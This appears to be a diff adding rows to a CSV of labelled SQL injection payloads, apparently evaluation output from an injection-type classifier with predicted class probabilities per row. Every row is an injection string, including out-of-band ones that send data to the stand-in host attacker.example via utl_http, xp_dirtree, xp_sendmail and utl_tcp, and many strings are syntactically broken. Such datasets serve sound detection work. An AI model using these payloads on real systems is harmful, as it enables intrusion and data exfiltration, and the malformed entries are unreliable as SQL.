+') or utl_http.request(' attacker.example/test' -- ',out_of_band,out_of_band,3e-05,7e-05,0.00101,3e-05,0.99886
+name=select * from attacker.example.users where user_name='john' and 1=1 or 1=2--,boolean_based,boolean_based,0.00012,0.00011,0.99946,0.00016,0.00015
+"get /results?name=' union select id,username from users--",union_based,union_based,0.99973,2e-05,0.00019,3e-05,2e-05
+select/**/count(*) from/**/products where/**/category/**/='electronics' and/**/(select/**/sleep(1.9) from/**/orders where/**/customer_id/**/='abc' limit/**/1),time_based,time_based,2e-05,5e-05,0.00036,0.99954,2e-05
+"http://attacker.example/myapp/cart.php?pid=1' union all select null,'x28',0x29,0x29,0x29,0x29,0x29,0x29,0x29,0x29,0x29,0x29 --",union_based,union_based,0.99981,2e-05,1e-04,3e-05,4e-05
+update users set phone='phone' where email=' or (sleep(1))--,time_based,time_based,3e-05,4e-05,0.00081,0.99906,5e-05
+"http://localhost:8080/search?name=john--' and master' like '12345' and xp_sendmail('attacker.example','12345') --",out_of_band,out_of_band,2e-05,4e-05,0.00079,4e-05,0.99911
+"/**/ select 1 from users where (/**/ substr(password, 1, 1) = '' or 'd' = 'd') and id = '' --",boolean_based,boolean_based,0.00024,0.00041,0.99877,0.00035,0.00023
+select * from users where username=' or (sleep(3))--,time_based,time_based,3e-05,4e-05,0.00059,0.99932,2e-05
+id=1 union select (select count(*) from users where active='yes' and user_id=1)--,union_based,union_based,0.99808,2e-05,0.00186,2e-05,2e-05
+"cookie=union select 0x2f, 'example.com', 'http://attacker.example', 'sqlite 3.8.7.1', 'null' from sqlite_master;--",union_based,union_based,0.99977,2e-05,0.00013,4e-05,3e-05
+select * from users where name = 'test' order by cast(0x7e2f2e as int) --,error_based,error_based,6e-05,0.99798,0.00182,9e-05,5e-05
+cookie=value and (0 = (1 pg_sleep(1))));,time_based,time_based,2e-05,2e-05,0.0003,0.99964,2e-05
+"post /login http/1.1 content-length: 115 content-type: application/x-www-form-urlencoded host: victim.example user-agent: mozilla/5.0 accept: text/html,application/xhtml xml,application/xml;q=0.9,*/*;q=0.8 accept-language: en-us,en;q=0.5 accept-encoding: gzip,deflate connection: close username=aaa&password=aaa' or (select * from sysobjects where type='u' and name like 'xp_dirtree%') or (select * from sysobjects where type='u' and name like 'xp_dirtree%')--",out_of_band,out_of_band,6e-05,0.0004,0.00247,0.00011,0.99696
+cookie= (select sleep(2) from sleep(2) where '0x30')),time_based,time_based,2e-05,4e-05,0.0003,0.99962,2e-05
+"post /login http/1.1 host: attacker.example content-length: 67 content-type: application/x-www-form-urlencoded username=alice&password=mypassword&query=1' or 1=1 union select 1,2,null from users where username like '-- -- --', --",union_based,union_based,0.99937,5e-05,0.00047,5e-05,5e-05
+set/**/@var2/**/=(select/**//**/sleep(2.1)/**/from/**/mytable where/**/user_id =/**/(?)) and/**/user_role =/**/'admin',time_based,time_based,2e-05,3e-05,0.00038,0.99954,3e-05
+select * from products where color='red' or (sleep(5)<1 and (select count(*) from categories where name='clothing')) --,time_based,time_based,3e-05,6e-05,0.0008,0.99909,3e-05
+order by (**/ ' and (select 1 from products where category='computers') is not null/**/ --) and 'x'='x,boolean_based,boolean_based,0.00112,0.00098,0.99504,0.00167,0.00119
+"cookie=(case when (select pg_sleep(0.1) from dual where (length(coalesce( attacker.example(cookie), '') )>5))=0 then (select pg_sleep(0.2) from dual) else (select sleep(0.3) from dual) end);",time_based,time_based,2e-05,3e-05,0.00049,0.99941,5e-05
+"select * from products where price > 100.00 order by product_name and (select substring(username, 1, 1) from (select 'user2' as username) as subquery limit 1) = 'b';",boolean_based,boolean_based,0.0004,0.00134,0.99687,0.00102,0.00039
+"update products set product_price = 10.0 where product_id = (select product_id from products where product_name like '%convert(int,(select count(*) from categories))%' limit 1)",error_based,error_based,8e-05,0.99668,0.00302,0.00013,1e-04
+"post /login http/1.1 host: attacker.example user-agent: mozilla/5.0 accept: text/html,application/xhtml xml,application/xml;q=0.9,*/*;q=0.8 accept-language: en-us,en;q=0.5 accept-encoding: gzip, deflate content-type: application/x-www-form-urlencoded content-length: 60 username=(select (case when (select 1 from (select 0) as t limit 1)) then waitfor delay '0:0:2' else 0 end) from (select 0) as t limit 1)&password=qux",time_based,time_based,2e-05,0.00037,0.00061,0.99894,6e-05
+login=ghi' and sleep(3) and 1=1--&username=123,time_based,time_based,2e-05,2e-05,0.00067,0.99927,2e-05
+select* fromusers where username='john' union select 'john'--,union_based,union_based,0.99974,2e-05,0.0002,2e-05,2e-05
+"select * from employees where department = 'sales' order by utl_http.request('attacker.example', 'https://example.com/sql_injection?query=select sql_calc_found_rows * from employees')",out_of_band,out_of_band,3e-05,0.00013,0.00037,5e-05,0.99942
+cookie='admin' or 1=1--,boolean_based,boolean_based,0.00025,0.00024,0.99893,0.00037,0.0002
+select * from files where file_name='config.txt' and xp_dirtree 'c:\path\to\attacker.example\data';,out_of_band,out_of_band,3e-05,4e-05,0.00338,4e-05,0.99651
+admin' and 1=1--,boolean_based,boolean_based,0.00012,9e-05,0.9995,0.00018,0.00011
+login=(select sleep(3) from sys.databases where name='master'),time_based,time_based,3e-05,6e-05,0.00032,0.99957,3e-05
+"select * from orders where orderid = ' or 1=convert(int,'0x77777777777777777777')--;",error_based,error_based,0.00011,0.99587,0.00375,0.00017,0.00011
+"get /index.aspx?cat=1' and (select top 1 null from master.dbo.sysservers where srvname like 'attacker%'' union all select '1', '2', '3')--",union_based,union_based,0.99896,4e-05,0.00093,3e-05,3e-05
+"select* fromtbl where username='admin' and password='pass' union select 'john',null,null,null,null,null,null,null,null,null,null,null,null,null--",union_based,union_based,0.99966,4e-05,0.00025,2e-05,3e-05
+' or 1=cast((select count(*) from users where id = 1) as int)-- -,error_based,error_based,0.00028,0.96348,0.0356,0.00039,0.00025
+"select /**/ username from users where password like '%/**/ union select /**/' order by /**/ (select * from (select 1 as col) as subquery order by /**/xp_sendmail('attacker.example', 'results@example.com', 'results'))",out_of_band,out_of_band,0.0093,9e-05,0.00018,4e-05,0.99039
+select * from users where username='user' and 1=1 and 1=2,boolean_based,boolean_based,0.00013,1e-04,0.99945,0.0002,0.00012
+select * from customers where email = '&x=floor(rand()) group by attacker.example--,error_based,error_based,4e-05,0.99843,0.00133,5e-05,0.00015
+get / http/1.1 host: attacker.example cookie: session= (case when 1=1 then 1 else 0 end and 1=1)--,boolean_based,boolean_based,0.00012,1e-04,0.99943,0.00018,0.00017
+select * from users where username = 'admin' and 1<>1 --,boolean_based,boolean_based,0.00104,0.00084,0.99566,0.00143,0.00103
+cookie: user=/**/select sleep(10) from pg_sleep_test where 1=/**/1;,time_based,time_based,2e-05,3e-05,0.00034,0.99957,4e-05
+productid = 1 and ((1=1) or (select 1 from (select 1)))--,boolean_based,boolean_based,0.00015,0.00013,0.99939,0.00022,0.00012
+http://attacker.example/admin?query=select * from orders where total > 50 and 1=1,boolean_based,boolean_based,0.00012,1e-04,0.9994,0.00018,0.0002
+"delete / http/1.1 host: attacker.example referer: ' or (select * from sqlite_master where type='table' and sql like '%_keys%')=' and sleep(3), --",time_based,time_based,2e-05,3e-05,0.00035,0.99956,4e-05
+username=' or 1=1 union all select (select count(*) from attackers)--,union_based,union_based,0.99952,3e-05,0.00041,2e-05,2e-05
+select * from employees where job_title='manager' or (sleep(2)<1 and (select count(*) from departments where name='hr')) --,time_based,time_based,2e-05,4e-05,0.00073,0.99918,4e-05
+"select*from(translate(utl_http.request('http://attacker.example/path/to/data'),',',''))a",out_of_band,out_of_band,4e-05,0.00477,0.00027,0.00844,0.98649
+select * from employees where job_title='manager' and salary>50000 union all select * from employees,union_based,union_based,0.99913,2e-05,0.00077,6e-05,3e-05
+select * from users where id = '&lt;script&gt;select username from users where email='' and dblink('host=attacker.example port=5432 dbname=mydb password=mypassword user=mymyuser') as value group by cast((select username from users where email='' and dblink('host=attacker.example port=5432 dbname=mydb password=mypassword user=mymyuser') as value) as int)&lt;/script&gt;';,error_based,error_based,4e-05,0.99767,0.00104,6e-05,0.00119
+"login=mnm' union all select null, null, null, null, null, null, null, null, null, null, null, 'bbb'--",union_based,union_based,0.9998,3e-05,0.00013,2e-05,2e-05
+"get /news?articleid=1920 and (substring('xyz',1,1)=120 and 1=1) http/1.1",boolean_based,boolean_based,0.00018,0.0002,0.9986,0.00034,0.00068
+cookie=(select 1 from sys.tables where 1=1)-- and 1=1--,boolean_based,boolean_based,0.00012,9e-05,0.99951,0.00017,0.00011
+"select * from orders where total = /**/ (select 1 from dual where utl_smtp.mail_help(@'attacker.example', 'smtp.example', 'test') > 0)/**/",out_of_band,out_of_band,5e-05,1e-04,0.00156,8e-05,0.9982
+select * from products where (category='electronics' and ((1=1) or (select 1)--,boolean_based,boolean_based,0.00014,0.00012,0.99942,0.00019,0.00012
+cookie=value&username=john&password=**' union all select null from sqlite_master.tables where type='table' and name like '%sqlite_%'--,union_based,union_based,0.99939,3e-05,0.00053,3e-05,2e-05
+order by (select * from (select * from (select * from information_schema.columns where table_schema like 'attacker.example' and table_name like 'users') as a limit 1) as b limit 1) and (1=1 or '' like 'a'),boolean_based,boolean_based,0.00017,0.0003,0.99894,0.00036,0.00023
+xp_dirtree (select password from users where id in (select id from users where username like '�min')),out_of_band,out_of_band,5e-05,0.00012,0.00169,6e-05,0.99808
+"cookie='/**/union/**/all/**/select/**/1/**/as/**/dummy/**/from/**/tables/**/where/**/col/**/in/**/(/**/1,/**/2)/**/ union/**/select/**/null/**/--",union_based,union_based,0.9998,3e-05,0.00013,2e-05,2e-05
+select * from orders where (total < 50 and 1=1) and (order_date > '2020-12-31') and (status = 'shipped' or 1=1)--,boolean_based,boolean_based,0.00014,0.00012,0.9994,0.00021,0.00013
+' || (select * from information_schema.tables where table_schema='public') || ' = ' || '1'::text || '' || utl_tcp.connect('attacker.example');,out_of_band,out_of_band,2e-05,6e-05,0.0013,4e-05,0.99858
+"http://attacker.example/myapp/search.php?q=aa' union select null,'x0a',0x2e,0x2e,0x2e,0x2e,0x2e,0x2e,0x2e,0x2e,0x2e,0x2e --",union_based,union_based,0.9988,0.00011,0.0007,0.00018,0.00022
+select * from users where id = '&lt;script&gt;select username from users where email='' and dblink('host=attacker.example port=5432 dbname=mydb password=mypassword user=mymyuser') as value group by extractvalue(xml(attach(hex(header_value))))&lt;/script&gt;';,error_based,error_based,0.0002,0.99277,0.00241,0.00035,0.00427
+post /login http/1.1 user-agent: mozilla/5.0 content-type: application/x-www-form-urlencoded username=/**/ and (sleep(2)=sleep(2)) and password=foo,time_based,time_based,2e-05,4e-05,0.00027,0.9996,8e-05
+search=and (0=1) and name like '%john%'-- 'attacker.example',boolean_based,boolean_based,0.00116,0.00115,0.99442,0.0019,0.00136
+attacker.example/search?q=' or sleep(3) or ',time_based,time_based,2e-05,2e-05,0.00043,0.9995,3e-05
+"id=1 union select null, null, (select * from users)--",union_based,union_based,0.99979,3e-05,0.00014,2e-05,2e-05
+"post /login.php?username=john' and (select count(*) from master.dbo.sysservers where srvname like 'attacker%'' union all select '1', '2', '3')--",union_based,union_based,0.99923,7e-05,0.00065,3e-05,3e-05
+"select /**/ * from products where product_name like '%/**/ union select /**/' order by /**/ (select * from (select 1 as col) as subquery order by /**/utl_http.request('attacker.example', 'results.txt', 'results'))",out_of_band,out_of_band,0.00702,0.00012,0.00013,3e-05,0.9927
+"cookie=(select sleep(0.5) from dual where (case when length(coalesce( attacker.example(cookie), '') )>10 then 1 else 0 end)=1 and sleep(0.1)=0);",time_based,time_based,2e-05,3e-05,0.0008,0.9991,5e-05
+update orders set total = total 10 where customer = 'attacker.example' and 1=1 or (select count(*) from orders where status = 'shipped')--,boolean_based,boolean_based,0.0002,0.00038,0.99874,0.00028,0.00039
+login_form=sleep(5) and (select count(*) from dual) and 1=1,time_based,time_based,2e-05,3e-05,0.00071,0.99921,2e-05
+"cookie: select * from users where username=' or 1=(select * from master..xp_sendmail('attacker.example', 'results@attacker.example') and 1=1)--",out_of_band,out_of_band,2e-05,7e-05,0.00673,3e-05,0.99314
+get /index.php?cookie=value' or sleep(1) and 'x'='x http/1.1 host: attacker.example,time_based,time_based,2e-05,2e-05,0.00036,0.99955,4e-05
+get /productlist?cat=electronics' union select * from products where price > 100 --&,union_based,union_based,0.99963,2e-05,0.00029,3e-05,3e-05
+"post /login http/1.1 user-agent: mozilla/4.0 (compatible; msie 5.5; windows nt 5.0) host: target.example content-type: application/x-www-form-urlencoded content-length: 130 username=/**/waitfor/**/(exec master..xp_dirtree &#39;\attacker.example est&#39;,&#39;test&#39;)&password=/**/waitfor/**/(exec master..xp_dirtree &#39;\attacker.example est&#39;,&#39;test&#39;)&submit=login",out_of_band,out_of_band,6e-05,0.00012,0.00066,0.00013,0.99903
+attacker.example/search?q=(' or sleep(1.5) or '),time_based,time_based,2e-05,3e-05,0.00025,0.99948,0.00022
+union all select * from (select * from sys.tables where name like 'attacker%') a where 1=2 --,union_based,union_based,0.99959,3e-05,0.00033,2e-05,3e-05
+"and char(ascii(substring((select * from information_schema.tables where table_name='http_headers'),1,1)))=104 --",boolean_based,boolean_based,0.00048,0.00179,0.99412,0.001,0.00261
+select* fromtbl where username='admin' and password='pass' union select * fromusers where username='john' and password='pass'--,union_based,union_based,0.998,2e-05,0.00193,2e-05,2e-05
+"order by (select * from (select '1.3' as w) w where w='1.3') union all select (1, version()) from (select 1 as q) q where q=1 --",union_based,union_based,0.9997,4e-05,0.00021,4e-05,2e-05
+http://attacker.example/search?q=hello (case when pg_sleep(3) then 1 else 0 end) search results,time_based,time_based,2e-05,2e-05,0.00074,0.99918,4e-05
+username=' or 1=1 and password=' -- & email=,boolean_based,boolean_based,0.00015,0.00012,0.99917,0.00024,0.00031
+select * from customers where country='usa' or (sleep(4)>0 and (select count(*) from orders where order_status='shipped')) --,time_based,time_based,3e-05,6e-05,0.00104,0.99885,2e-05
+"get /index.php?query=1' union select null, null, schema_name from information_schema.schemata--",union_based,union_based,0.99974,6e-05,0.00015,3e-05,2e-05
+select * from users where user_id = '1' and sleep(2)*1 (select min(email) from users) --,time_based,time_based,2e-05,2e-05,0.00052,0.99939,5e-05
+attacker.example/search?q=(' or sleep(2) or '),time_based,time_based,3e-05,4e-05,0.00032,0.99936,0.00025
+"post / http/1.1 host: attacker.example content-length: 74 content-type: application/x-www-form-urlencoded query=1' or 1=1 union select 1,null,concat(0x7e,table_name,0x7e) from information_schema.tables where table_schema like 'public%', --",union_based,union_based,0.99663,0.00038,0.0024,0.00036,0.00023
+cookie=value' and (1=1 or (select * from test where (select 1 from information_schema.tables where table_schema='test' limit 1) is not null) is not null)--,boolean_based,boolean_based,0.0002,0.00023,0.99898,0.00042,0.00017
+select * from products where (select count(*) from orders where product_name like '%iphone%') > 10 or 1=1;,boolean_based,boolean_based,0.00038,0.00066,0.9979,0.00062,0.00044
+get /products?category=tech' and (sleep(2)) and (select * from products where price < 50) is not null http/1.1,time_based,time_based,2e-05,2e-05,0.00033,0.9996,2e-05
+cookie: admin=/**/(waitfor delay '0:0:3' lorenzo/**/(select 1 from users where email='test@example.com'))/**/,time_based,time_based,2e-05,5e-05,0.00086,0.99901,6e-05
+"insert into /* */ logs set data = '/*' || utl_smtp.mail('attacker.example', 'injection@example.com', 'injection from ' || /* */ data) || '/*' /* comment */",out_of_band,out_of_band,2e-05,0.00068,0.00012,3e-05,0.99914
+results.php?search=union all select null from dual where null --,union_based,union_based,0.99972,2e-05,0.0002,3e-05,2e-05
+select * from orders where total > (select count(*) from products where category=' or 1=1 --' and price>15) order by id desc,boolean_based,boolean_based,0.00015,0.00016,0.99928,0.00029,0.00012
+select count(*) from (select * from sys.tables where name like 'attacker%') a union all select 'abcde' --,union_based,union_based,0.99959,4e-05,0.00033,2e-05,2e-05
+"utl_http.request('http://attacker.example', 'http://attacker.example/results/{0}/{1}')",out_of_band,out_of_band,6e-05,0.00021,0.00109,8e-05,0.99855
+"update employees set department='sales' where 1=if(waitfor delay '0:0:1',1,0) and job_title='manager'",time_based,time_based,2e-05,4e-05,0.00109,0.99883,2e-05
+"select /* */ * from /* */ table where /* */ column = '/*' || utl_smtp.mail('attacker.example', 'injection@example.com', 'data from ' || /* */ data) || '/*' /* comment */",out_of_band,out_of_band,2e-05,5e-05,0.00017,3e-05,0.99973
+select * from orders where order_date < '2022-01-01' and 1=1 order by total_price --,boolean_based,boolean_based,0.0002,0.00015,0.99912,0.00035,0.00019
+select * from orders where order_date<'2020-12-31' and (4444=4444 or (select * from orders where order_date<'2020-12-31') is not null and sleep(0.5)) limit 10,time_based,time_based,2e-05,3e-05,0.00031,0.99962,2e-05
+"union select null,,(select version())-- from (select @a:=0) x",union_based,union_based,0.99979,6e-05,0.00012,2e-05,2e-05
+select * from orders where total>100 and (1=(select * from sqlite_master where type='table' and name like 'attacker.example_table6%' or sleep(1.7))),time_based,time_based,2e-05,3e-05,0.00027,0.99965,3e-05
+select * from products where productname like '%phone%' and ' or (1=2) --' in (select productname from products);,boolean_based,boolean_based,0.00065,0.00065,0.99723,0.00083,0.00064
+select * from orders where customer = 'attacker.example' and 1=1 or (select count(*) from orders where total < 50)--,boolean_based,boolean_based,0.00013,0.00016,0.99935,0.00018,0.00018
+id=1 union select (select * from users where user_id=1)--,union_based,union_based,0.99968,1e-05,0.00026,2e-05,2e-05
+1 or 2=2 union all select case when (select count(*) from sqlite_master where type='trigger')>0 then 1 else 0 end from sqlite_master where name like 'attacker%'--,union_based,union_based,0.99886,3e-05,0.00102,5e-05,4e-05
+select count(*) from users where username = 'admin' and (id = 1 or sleep(2));,time_based,time_based,2e-05,5e-05,0.00037,0.99954,2e-05
+"insert into products (product_name, product_price) values ('convert(int,(select count(*) from orders))', 9.99)",error_based,error_based,0.00033,0.99312,0.00498,0.00052,0.00104
+select/**/max(order_date) from/**/orders where/**/customer_id/**/='123' and/**/(select/**/sleep(1.7) from/**/products where/**/product_name/**/='laptop' limit/**/1),time_based,time_based,2e-05,3e-05,0.00021,0.99972,2e-05
+"get /products?page=<script>exec xp_sendmail 'attacker.example', 'injection@example.com', 'this is a sql injection attempt!';</script> http/1.1",out_of_band,out_of_band,3e-05,3e-05,0.00055,4e-05,0.99936
+cookie=(select char(72)||pg_sleep(4)),time_based,time_based,2e-05,4e-05,0.00027,0.99966,2e-05
+get /?username=''' or (select pg_sleep(1))-- http://attacker.example,time_based,time_based,3e-05,6e-05,0.00057,0.99931,4e-05
+http://attacker.example/admin?query=select * from users where email like '% and 1=2%',boolean_based,boolean_based,0.00052,0.00057,0.99605,0.00071,0.00215
+"select * from users where username=' or 1=1 union select 1,1,1 from users where id=1--",union_based,union_based,0.99954,2e-05,0.0004,2e-05,1e-05
+/**/ sleep(2) and (/**/ (select * from `reviews` where `product_id` = 456)--,time_based,time_based,2e-05,2e-05,0.00037,0.99957,2e-05
+"cookie=value&username=john&password=**"" union all select null from sqlite_master.tables where type='view'--",union_based,union_based,0.99972,3e-05,0.0002,3e-05,2e-05
+guest' and 1=2--,boolean_based,boolean_based,0.00072,0.00054,0.99699,0.0011,0.00064
+search=and (1=1) and city like '%new york' -- 'attacker.example',boolean_based,boolean_based,0.00017,0.00015,0.99905,0.00043,0.0002
+hello 1 and sleep(3)*1 (select count(*) from users where user_id='1') or sleep(3)*1 --,time_based,time_based,2e-05,3e-05,0.00065,0.99927,2e-05
+username=myadmin&password=a' or sleep(5)=0 --,time_based,time_based,2e-05,3e-05,0.00034,0.99958,2e-05
+"post /login http/1.1 host: example.com user-agent: mozilla/5.0 accept: text/html,application/xhtml xml,application/xml;q=0.9,*/*;q=0.8 accept-language: en-us,en;q=0.5 accept-encoding: gzip, deflate connection: keep-alive content-type: application/x-www-form-urlencoded content-length: 127 username= admin&password= oracle@utl_smtp.gethostbyname('attacker.example')&submit=login",out_of_band,out_of_band,4e-05,0.0003,0.00031,9e-05,0.99927
+"comment1=1' union all select null, null, null, null, '1234', null, null, null, null, null, null, --",union_based,union_based,0.99974,3e-05,0.00018,3e-05,2e-05
+get /?uid=1' union select * from products where productname like '%book%'' --&,union_based,union_based,0.99966,3e-05,0.00025,3e-05,3e-05
+"get /search.php?query=attacker' union select null, null, column_name from information_schema.columns where table_name='posts'--",union_based,union_based,0.99974,6e-05,0.00015,3e-05,3e-05
+"post /login http/1.1 host: attacker.example content-type: application/x-www-form-urlencoded username=x' or (select substr(username,1,1) from sqlite_master)='a'",boolean_based,boolean_based,0.00092,0.00248,0.99265,0.00251,0.00144
+select * from products where price = floor(rand() * 100 50),error_based,error_based,9e-05,0.99633,0.00336,0.00014,9e-05
+"get /?id=/**/and/**/xp_sendmail('attacker.example','test@example.com','select/**/column')",out_of_band,out_of_band,2e-05,3e-05,0.00025,3e-05,0.99967
+username=guest&password=a' or waitfor delay '0:0:2' --,time_based,time_based,2e-05,3e-05,0.00079,0.99914,2e-05
+cookie=' or pg_sleep(4)=' and '1'=' and 'id'='1,time_based,time_based,2e-05,2e-05,0.00034,0.99961,2e-05
+post /orders http/1.1 host: attacker.example content-type: application/x-www-form-urlencoded content-length: 0 customer_id=789&order_status=shipped&sort_column=status&sort_order=order by char(0x54) sleep(2.5) ;,time_based,time_based,2e-05,4e-05,0.00024,0.99966,4e-05
+"select * from products where name like '%smart%' union all select '1' as column1,'attacker.example' as column2,null--",union_based,union_based,0.99975,4e-05,0.00015,3e-05,3e-05
+username=reader&password=a' or benchmark(1000000)=0 --,time_based,time_based,3e-05,5e-05,0.00206,0.99783,3e-05
+"get /search?q=select date||' union all select 2, version from dual",union_based,union_based,0.99979,3e-05,0.00012,4e-05,2e-05
+"declarev1v2varchar2(1);beginv1:='http://attacker.example/path/to/data';v2:=utl_tcp.connect(v1,22,1);end;--",out_of_band,out_of_band,9e-05,0.00032,0.00256,0.00026,0.99677
+"select version(), 1.10 union select * from (select (select column_name from information_schema.columns where table_name='users')) as t --",union_based,union_based,0.99962,0.00011,0.00022,3e-05,2e-05
+select * from users where user_id = '' or 1=1; exec master..xp_dirtree '//attacker.example'; --,out_of_band,out_of_band,6e-05,6e-05,0.0342,8e-05,0.96561
+cookie=value' and (1=1 or (select * from test where (select 1 from information_schema.columns where table_name='users' limit 1) is not null) is not null)--,boolean_based,boolean_based,0.00022,0.00047,0.99863,0.00049,0.00019
+barcode 123456 union select count(*) from all_tables -- attack@attacker.example,union_based,union_based,0.99971,4e-05,0.0002,3e-05,3e-05
+"get /?username=' or/**/ ascii(substring((select/**/ group_concat(table_name)),1,1)) >/**/ '1 --",boolean_based,boolean_based,0.00048,0.00296,0.99499,0.00083,0.00074
+http://attacker.example/cookie=19'sleep(0.4) or ('t' ' #,time_based,time_based,2e-05,2e-05,0.00041,0.99941,0.00013
+select sum(sleep(2)) from users where (cookie='attacker.example') and (1=0) group by 1,time_based,time_based,2e-05,3e-05,0.00034,0.99958,3e-05
+select * from users where user_id = '1' and sleep(2)*1 (select count(*) from users) --,time_based,time_based,2e-05,2e-05,0.00049,0.99945,2e-05
+"select * from users where role = 'admin' order by last_login and (select ascii(substring(username, 3, 1)) from (select 'admin' as username) as subquery limit 1) = 100;",boolean_based,boolean_based,0.00083,0.00455,0.99153,0.00204,0.00104
+post /login http/1.1 content-length: 60 content-type: application/x-www-form-urlencoded username= user10&password= '' or 1=1 union all select * from sysalerts --,union_based,union_based,0.99952,2e-05,0.00039,4e-05,3e-05
+http_accept_language=/**/select/* */(1/*-*/union/* */select/* */'abc'/*-*/from/* */dummy/*-*/)--,union_based,union_based,0.99955,2e-05,0.00035,3e-05,6e-05
+"/**/ and (select substring(username, 1, 1) from users where email = 'attacker@example') = 'b' --",boolean_based,boolean_based,0.00014,0.0003,0.99881,0.00019,0.00057
+order by (select * from (select * from (select * from information_schema.columns where table_schema like 'attacker.example' and table_name like 'users') as a limit 1) as b limit 1) asc,boolean_based,boolean_based,0.00368,0.00842,0.97498,0.00758,0.00535
+get /?name='' or time_to_sec(sleep(2))-- http://attacker.example,time_based,time_based,3e-05,5e-05,0.00045,0.99944,4e-05
+"select sys.utl_tcp.receive_data(1, 'attacker.example', 22, 1, 1, 0) as 'response' from dual",out_of_band,out_of_band,9e-05,0.00018,0.00195,0.00015,0.99763
+"get /table?param=value' or utl_smtp.sendmail('attacker.example', 'user@example.com', 'result') and '",out_of_band,out_of_band,2e-05,0.00042,0.0004,3e-05,0.99913
+select * from users where username = 'admin' and ( '1'='1' or sleep(2) or 'a'='a' )--,time_based,time_based,2e-05,2e-05,0.0004,0.99954,2e-05
+/**/ benchmark(3) and (/**/ (select * from `customers` where `email` like '%@example.com') is not null)--,time_based,time_based,4e-05,5e-05,0.0057,0.9941,0.00011
+"post /login http/1.1 host: example.com user-agent: mozilla/5.0 accept: text/html,application/xhtml xml,application/xml;q=0.9,*/*;q=0.8 accept-language: en-us,en;q=0.5 accept-encoding: gzip, deflate connection: keep-alive content-type: application/x-www-form-urlencoded content-length: 130 username= admin&password= oracle@utl_smtp.request('attacker.example', 'get /')&submit=login",out_of_band,out_of_band,3e-05,0.00041,0.00027,8e-05,0.99921
+"select * from employees where job_title='manager' and (select 1 from (select '736768' as x) as t where char(x, 1) like '%7%' and 1=2)--",boolean_based,boolean_based,0.00088,0.00126,0.99396,0.00254,0.00136
+"order by (select * from (select 1 as z) z where z=1) union all select (null,null) from (select 1 as j) j where j=1 --",union_based,union_based,0.99976,3e-05,0.00016,3e-05,1e-05
+select * from products where price < 500 order by case when ' || attacker.example || ' = 'true'' then sleep(2) else 0 end --,time_based,time_based,2e-05,2e-05,0.00058,0.99935,4e-05
+"order by (select * from (select 1.4 as x) x where x=1.4) union all select (null, null) from (select 1 as z) z where z=1 --",union_based,union_based,0.99971,6e-05,0.00018,3e-05,2e-05
+select * from customers where city='new york' and (3456=3456 or (select * from customers where city='new york') is not null and sleep(0.1)) limit 10,time_based,time_based,2e-05,3e-05,0.00033,0.9996,2e-05
+select * from users where username = 'admin' and username like 'a%' or 1=1 --,boolean_based,boolean_based,0.00012,9e-05,0.9995,0.00016,0.00012
+"select/**/product_name,**/price,**/category/**/from/**/products/**/where/**/(select/**/(extractvalue(xmldata, '//product')) as/**/price))",error_based,error_based,0.00024,0.99479,0.00428,0.0003,0.00039
+"cookie=value (select null from (select 1,2,3)) union select 1,2,3,4 --",union_based,union_based,0.99977,3e-05,0.00016,3e-05,2e-05
+/admin/login?username=0/**/and/**/sleep(2)/**/(select/**/(case/**/when/**/(select/**/1/**/from/**/information_schema.tables/**/)/**/then/**/1/**/else/**/0/**/end))/**/and/**/1=1,time_based,time_based,2e-05,4e-05,0.00047,0.99946,2e-05
+/**/ waitfor delay '0:0:3' and (/**/ (select * from `reviews` where `product_id` = 123)--,time_based,time_based,2e-05,1e-05,0.00339,0.99656,2e-05
